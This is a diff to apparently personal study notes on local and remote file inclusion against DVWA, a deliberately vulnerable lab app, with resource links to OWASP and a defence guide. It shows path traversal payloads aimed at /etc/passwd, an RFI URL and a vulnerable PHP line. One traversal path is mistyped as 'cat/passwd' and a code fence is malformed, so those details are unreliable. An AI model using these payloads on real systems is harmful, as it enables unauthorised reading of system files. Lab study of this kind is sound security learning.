@@ -61,7 +61,31 @@ www.test.com/index.php?file=../../../../../../etc/passwd%00jpg
 
 * **RFI**
 
+The payload here will be any website
+```
+http://localhost/DVWA-master/vulnerabilities/lfi/?file=http://www.google.com
+``
+* **LFI**
 
+Takes input without sanitation and filters
+View source code
+```
+$ file = $_GET['page'];
+```
+If we try:
+
+```
+http://localhost/DVWA-master/vulnerabilities/lfi/?file=../../../../../../cat/passwd
+```
+
+We will see a list of users.
+
+
+**Medium Security**
+
+* **RFI**
+
+* **LFI**
 # Resources
 * https://www.getastra.com/blog/cms/your-guide-to-defending-against-lfi-and-rfi-attacks/
 * https://www.owasp.org/index.php/Testing_for_Local_File_Inclusion
